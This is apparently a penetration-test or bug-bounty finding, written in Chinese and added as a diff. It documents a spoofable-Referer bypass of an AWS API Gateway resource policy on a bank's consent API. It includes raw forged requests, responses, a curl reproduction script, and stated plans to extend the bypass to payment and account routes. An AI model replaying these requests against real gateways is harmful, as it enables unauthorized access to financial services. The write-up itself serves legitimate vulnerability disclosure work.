@@ -1,0 +1,80 @@
+# AWS API Gateway 资源策略 Referer 白名单可伪造绕过
+
+## 背景
+目标同意门户 API（api.consent.<BANK_DOMAIN>）的 AWS API Gateway 资源策略用
+Referer 请求头做来源白名单，而不是签名/令牌/IP 限制。
+
+## 三段对照（同一 URL，只改 Referer）
+
+### 1) 基线：无 Referer → 资源策略拒绝
+```
+GET /consent/url HTTP/2
+Host: api.consent.<BANK_DOMAIN>
+User-Agent: <UA>
+```
+```
+HTTP/2 403
+{"message":"User: anonymous is not authorized to perform: execute-api:Invoke on resource: arn:aws:execute-api:sa-east-1:<ACCOUNT>:<APIID>/v1/GET/consent/url because no resource-based policy allows the execute-api:Invoke action"}
+```
+
+### 2) 伪造 Referer → 穿透至后端
+```
+GET /consent/url HTTP/2
+Host: api.consent.<BANK_DOMAIN>
+Referer: https://consent.<BANK_DOMAIN>/
+User-Agent: <UA>
+```
+```
+HTTP/2 400
+content-type: application/json
+access-control-allow-origin: https://consent.<BANK_DOMAIN>
+{"timestamp":"...","status":400,"error":"Bad Request","path":"/consent/url"}
+```
+400 是后端 Spring Boot 的默认错误体（path 字段为 Spring 风格），说明请求已经过网关进入业务应用。
+
+### 3) 阴性对照：非白名单 Referer
+```
+GET /consent/url HTTP/2
+Host: api.consent.<BANK_DOMAIN>
+Referer: https://evil.com
+```
+```
+HTTP/2 403  ... no resource-based policy allows the execute-api:Invoke action
+```
+→ 放行条件只取决于白名单内的 Referer 值，而该值可由客户端任意填写。
+
+## 穿透后再探真实路由（带同一 Referer）
+```
+GET /report/payments      -> 403 Missing Authentication Token   （API Gateway 路由不匹配）
+GET /actuator             -> 403 Missing Authentication Token
+GET /v3/api-docs          -> 403 Missing Authentication Token
+```
+三种回显用于区分：资源策略拒绝 / 路由不存在 / 已到后端。
+
+## 复现脚本（bash）
+```bash
+H=api.consent.<BANK_DOMAIN>; R=https://consent.<BANK_DOMAIN>/
+for ref in "" "$R/" "https://evil.com"; do
+  echo "=== Referer=[$ref]"
+  curl -sk --noproxy '*' --http2 -o /dev/null -D - \
+    ${ref:+-H "Referer: $ref"} -H 'User-Agent: Mozilla/5.0' \
+    "https://$H/consent/url" | sed -n '1p;/access-control-allow-origin/Ip'
+done
+# 期望第 1、3 组 403，第 2 组 400/2xx
+```
+
+## 复现判据
+- 403 与 400 的分界只随 Referer 变化（且 Referer 为站内前端源）；
+- 非白名单 Referer 与无 Referer 一样 403；
+- 响应 access-control-allow-origin 回显被伪造的源。
+三条同时成立即判定成立。
+
+## 证伪条件
+- 伪造白名单 Referer 仍 403；或
+- 去掉 Referer 也返回 400/2xx（说明校验与 Referer 无关）。
+实测均不成立。
+
+## 利用面与后续动作
+本手法是网关级通用绕过。当前唯一暴露路由 /consent/url 只回 400 参数校验、未泄露数据，
+故定 medium；一旦找到其它真实路由（同意创建/查询、accounts、payments、/open-banking/<api>/<version>/*）
+或补齐 /consent/url 所需参数，即可在同一绕过下继续推进。
